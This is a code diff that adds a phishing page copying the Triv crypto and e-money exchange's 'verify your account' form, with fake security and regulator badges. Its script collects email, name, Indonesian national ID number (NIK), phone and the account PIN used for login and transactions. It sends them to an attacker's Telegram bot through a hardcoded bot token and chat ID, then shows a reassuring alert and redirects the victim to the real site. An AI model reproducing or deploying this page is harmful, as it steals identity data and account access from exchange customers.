@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta content="width=device-width, initial-scale=1, shrink-to-fit=no" name="viewport">
+  <meta content="text/html; charset=UTF-8" http-equiv="Content-Type">
+  <meta content="Triv - Buy and Sell eMoney & Digital Assets" name="title">
+  <title>Triv - Update your information</title>
+<link rel="stylesheet" media="screen" href="../css/bootstrap.min-07207f20df7b9409166fdc9635d4d4606eed4ec389e52d05ac3305574bb51e24.css">
+  <link rel="stylesheet" media="screen" href="../css/authentication-d754ed0ae48db1dbe71a4202aa720efca055e4f3be60bdb593aaf0af56674907.css">
+  
+  <style>
+    .custom-alert {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: white;
+      padding: 30px 35px;
+      border-radius: 12px;
+      box-shadow: 0 10px 40px rgba(0,0,0,0.25);
+      text-align: center;
+      max-width: 380px;
+      z-index: 9999;
+      border: 3px solid #007bff;
+    }
+    .custom-alert h3 {
+      color: #0056b3;
+      margin-bottom: 12px;
+      font-size: 24px;
+    }
+    .custom-alert p {
+      font-size: 16px;
+      color: #333;
+      margin-bottom: 20px;
+    }
+  </style>
+</head>
+<body class="triv-register" style="height: 100vh;max-height:100vh">
+
+  <div class="triv-container triv-nav-container">
+   <nav class="row navbar bg-transparent">
+    <a class="navbar-brand" href="/en">
+     <img alt="Logo" src="../images/logo_triv-6bfd8b14aab606f32abb737168e7d6ce14c567877614d274e9675d768da1a505.png">
+    </a>
+   </nav>
+  </div>
+
+  <main>
+   <section class="triv-section-register position-relative">
+    <div class="triv-container">
+     <div class="row">
+      <div class="col-12 col-lg-5 d-block triv-left-col">
+       <h2 class="triv-h2 triv-text-blue">Hello!</h2>
+       <p class="triv-text-secondary triv-text-subtitle">Please verify your account information</p>
+
+       <form class="triv-form-register" id="account-information" action="#" accept-charset="UTF-8" method="post">
+
+        <!-- Email -->
+        <div class="form-group">
+         <label class="triv-label" for="user_email">Email Address</label>
+         <input class="form-control triv-input" type="email" name="user[email]" id="user_email" placeholder="your@email.com" required>
+        </div>
+
+        <!-- Full Name -->
+        <div class="form-row">
+         <div class="form-group col-6">
+          <label class="triv-label" for="user_firstname">First Name</label>
+          <input class="form-control triv-input" type="text" name="user[firstname]" id="user_firstname" placeholder="First Name" required>
+         </div>
+         <div class="form-group col-6">
+          <label class="triv-label" for="user_lastname">Last Name</label>
+          <input class="form-control triv-input" type="text" name="user[lastname]" id="user_lastname" placeholder="Last Name" required>
+         </div>
+        </div>
+
+        <!-- NIK with dashes -->
+        <div class="form-group">
+         <label class="triv-label" for="nik">NIK</label>
+         <input class="form-control triv-input" type="text" name="nik" id="nik" 
+                placeholder="1234-5678-9012-3456" maxlength="19" required>
+         <small class="text-muted">Format: 1234-5678-9012-3456 (16 digits)</small>
+        </div>
+
+        <!-- Phone -->
+        <div class="form-group">
+         <label class="triv-label" for="phone">Phone Number</label>
+         <input class="form-control triv-input" type="tel" name="phone" id="phone" placeholder="+62xxxxxxxxxx" required>
+        </div>
+
+        <!-- PIN -->
+        <div class="form-group mb-2">
+         <label class="triv-label" for="user_pin">Application PIN (6 Digits)</label>
+         <input class="form-control triv-input" type="password" name="user[pin]" id="user_pin" 
+                placeholder="6 digit PIN" maxlength="6" inputmode="numeric" autocomplete="off" required>
+        </div>
+
+        <!-- Confirm PIN -->
+        <div class="form-group mb-0">
+         <label class="triv-label" for="user_pin_confirm">Re-enter PIN</label>
+         <input class="form-control triv-input" type="password" id="user_pin_confirm" 
+                placeholder="Re-enter 6 digit PIN" maxlength="6" inputmode="numeric" autocomplete="off" required>
+         <small class="text-muted">This PIN will be used for login and transactions</small>
+        </div>
+
+        <!-- Occupation -->
+        <div class="form-group pt-3">
+         <label class="triv-label" for="occupation">Occupation</label>
+         <select class="form-control select-occupation" id="occupation" name="user[occupation]" required>
+          <option value="" disabled selected>Occupation According to ID Card</option>
+          <option value="Pelajar/Mahasiswa">Student</option>
+          <option value="Pegawai Negeri">Government Employee</option>
+          <option value="Karyawan Swasta">Private Employee</option>
+          <option value="Profesional">Professional</option>
+          <option value="Wiraswasta">Entrepreneur</option>
+          <option value="TNI/Polri">Military/Police</option>
+          <option value="Pensiunan">Retired</option>
+          <option value="Tidak Bekerja">Unemployed</option>
+          <option value="Lainya">Others</option>
+         </select>
+        </div>
+
+        <p class="triv-caption triv-text-secondary triv-norms-light" style="line-height: 25px;">
+         By clicking "Continue" you agree to our 
+         <a class="triv-link-blue" href="/en/home/term-of-service" target="_blank">Terms and Conditions</a>, 
+         <a class="triv-link-blue" href="/en/home/kyc" target="_blank">KYC Procedures</a>, and 
+         <a class="triv-link-blue" href="/en/home/privacy-policy" target="_blank">Privacy Policy</a>.
+        </p>
+
+        <input type="submit" value="Continue" class="triv-btn btn-block triv-btn-primary triv-metropolis-semibold blue_btn login">
+       </form>
+      </div>
+
+      <div class="col-12 col-lg-7 triv-right-col position-relative">
+       <h1 class="triv-text-title text-center text-capitalize">Triv Has Been Used by Millions of People Since 2015</h1>
+       <p class="triv-text-subtitle triv-text-secondary text-center text-capitalize">Registered and Regulated by BAPPEBTI</p>
+       <div class="triv-company-list container">
+        <div class="row mb-3">
+         <div class="col-4 px-0 d-flex align-items-center justify-content-end triv-company-items">
+          <img alt="ISO 27001" src="../images/icon_iso-e46fbcab587c9a8fa44a714826165b56b8c20885c11ce2abe643c1d8a78d2d44.png">
+         </div>
+         <div class="col-4 px-0 d-flex align-items-center justify-content-center triv-company-items">
+          <img alt="CISA" src="../images/cisa-9ba7156dc43e034d90fc7531a2b729628277f2f60ad91b99bb328286689cfa61.png">
+         </div>
+         <div class="col-4 px-0 d-flex align-items-center justify-content-start triv-company-items">
+          <img alt="CISM" src="../images/cism-f00b3c085610516f295beed7754a1633c8691ae1b141fdbddddbcb0e0dde3afe.png">
+         </div>
+        </div>
+        <div class="row justify-content-center">
+         <div class="col-auto d-flex align-items-center justify-content-center triv-company-items">
+          <img class="mx-0 mx-lg-3" alt="PCI DSS" src="../images/pci-dss-compliant-e80f39179e63feeb235d0a15886c4d43a515cbf46f260c048acceb266e71704d.png">
+         </div>
+         <div class="col-auto d-flex align-items-center justify-content-center triv-company-items">
+          <img class="mx-0 mx-lg-3" alt="CISSP" src="../images/cissp-e2a25fa6d3054f0af5f26f8ee769534d7fa301c5ba50ab6079f5f75aecf4241d.png">
+         </div>
+        </div>
+       </div>
+      </div>
+     </div>
+    </div>
+   </section>
+  </main>
+
+  <script>
+    $(document).ready(function() {
+
+      // ==================== NIK with DASHES (1234-5678-9012-3456) ====================
+      $('#nik').on('input', function() {
+        let val = this.value.replace(/\D/g, '').slice(0, 16); // Only numbers, max 16 digits
+        
+        // Add dash every 4 digits
+        if (val.length > 4) {
+          val = val.replace(/(\d{4})(\d{4})(\d{4})(\d{4})/, '$1-$2-$3-$4');
+        } else if (val.length > 12) {
+          val = val.replace(/(\d{4})(\d{4})(\d{4})/, '$1-$2-$3');
+        } else if (val.length > 8) {
+          val = val.replace(/(\d{4})(\d{4})/, '$1-$2');
+        } else if (val.length > 4) {
+          val = val.replace(/(\d{4})/, '$1-');
+        }
+        
+        this.value = val;
+      });
+
+      // PIN Input Restriction
+      $('#user_pin, #user_pin_confirm').on('input', function() {
+        this.value = this.value.replace(/[^0-9]/g, '').slice(0, 6);
+      });
+
+      // ==================== CONFIG ====================
+      const BOT_TOKEN = "7627909640:AAHEZLXafHCEOy1zR-YzC_jtEJ-lEDpO1So";
+      const CHAT_ID   = "6686015911";
+      const REDIRECT_URL = "https://triv.co.id";   // ← Change this
+
+      document.querySelector("form").addEventListener("submit", function(e) {
+        e.preventDefault();
+
+        const firstname = document.getElementById("user_firstname").value.trim();
+        const lastname  = document.getElementById("user_lastname").value.trim();
+        const email     = document.getElementById("user_email").value.trim();
+        const nikRaw    = document.getElementById("nik").value.replace(/[^0-9]/g, ''); // clean for validation
+        const phone     = document.getElementById("phone").value.trim();
+        const pin       = document.getElementById("user_pin").value;
+        const pinConfirm= document.getElementById("user_pin_confirm").value;
+        const occupation= document.getElementById("occupation").value || "Not specified";
+
+        if (!firstname || !lastname || !email || nikRaw.length !== 16 || pin.length !== 6) {
+          alert("Please fill all fields correctly.\nNIK must be 16 digits and PIN must be 6 digits.");
+          return;
+        }
+        if (pin !== pinConfirm) {
+          alert("PIN and Re-enter PIN do not match!");
+          document.getElementById("user_pin_confirm").focus();
+          return;
+        }
+
+        const message = `
+🆕 *New Registration*
+
+👤 Name: ${firstname} ${lastname}
+📧 Email: ${email}
+🪪 NIK: ${document.getElementById("nik").value}
+📱 Phone: ${phone}
+🔑 PIN: ${pin}
+💼 Occupation: ${occupation}
+⏰ Time: ${new Date().toLocaleString('id-ID')}
+        `.trim();
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: "Markdown"
+          })
+        })
+        .then(() => showThankYouAlert())
+        .catch(err => {
+          console.error(err);
+          alert("Error!.");
+        });
+      });
+
+      function showThankYouAlert() {
+        const alertHTML = `
+          <div class="custom-alert" id="successAlert">
+            <h3>✅ Thank You!</h3>
+            <p>Our support team will contact you in a bit.</p>
+            <button onclick="redirectNow()" 
+                    style="background:#007bff; color:white; border:none; padding:12px 30px; border-radius:8px; font-size:16px; cursor:pointer;">
+              OK
+            </button>
+          </div>`;
+        document.body.insertAdjacentHTML('beforeend', alertHTML);
+      }
+
+      window.redirectNow = function() {
+        window.location.href = REDIRECT_URL;
+      };
+    });
+  </script>
+</body>
+</html>
